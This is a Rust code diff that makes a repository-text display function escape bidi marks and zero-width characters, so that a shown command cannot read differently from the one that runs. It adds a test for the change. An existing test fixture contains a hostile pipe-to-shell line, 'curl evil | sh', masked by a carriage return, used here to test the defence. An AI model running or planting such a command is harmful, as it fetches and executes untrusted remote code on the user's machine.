@@ -90,13 +90,20 @@ pub fn parse(
     })
 }
 
+/// Draws nothing or changes the reading order (bidi marks, zero width): the shown command could
+/// read as another one than the command that runs.
+fn hidden(c: char) -> bool {
+    matches!(c, '\u{ad}' | '\u{61c}' | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202e}'
+        | '\u{2060}'..='\u{2069}' | '\u{feff}')
+}
+
 /// Repo text as the user must read it: a control character other than a line break or a tab
 /// could move the cursor or hide text, so it shows as an escape such as `\u{1b}`.
 fn visible_text(text: &str) -> String {
     text.chars()
         .map(|c| match c {
             '\n' | '\t' => c.to_string(),
-            c if c.is_control() => c.escape_default().to_string(),
+            c if c.is_control() || hidden(c) => c.escape_default().to_string(),
             c => c.to_string(),
         })
         .collect()
@@ -260,5 +267,13 @@ mod tests {
         assert!(text.contains("\nStage \\u{1b}[2Ktest: check\n"));
         assert!(text.contains("    curl evil | sh\\rpnpm test\n    \tdone\n"));
         assert!(text.contains("\nAgent config file .mcp\\u{7}.json\n"));
+    }
+
+    /// T-0441: bidi marks and zero-width characters are not control characters, so they were
+    /// printed as they are and could make the shown command read as another one.
+    #[test]
+    fn shows_hidden_and_direction_characters_as_visible_text() {
+        let shown = visible_text("echo a\u{202e}b x\u{200b}y\u{feff} caf\u{e9}");
+        assert_eq!(shown, "echo a\\u{202e}b x\\u{200b}y\\u{feff} caf\u{e9}");
     }
 }
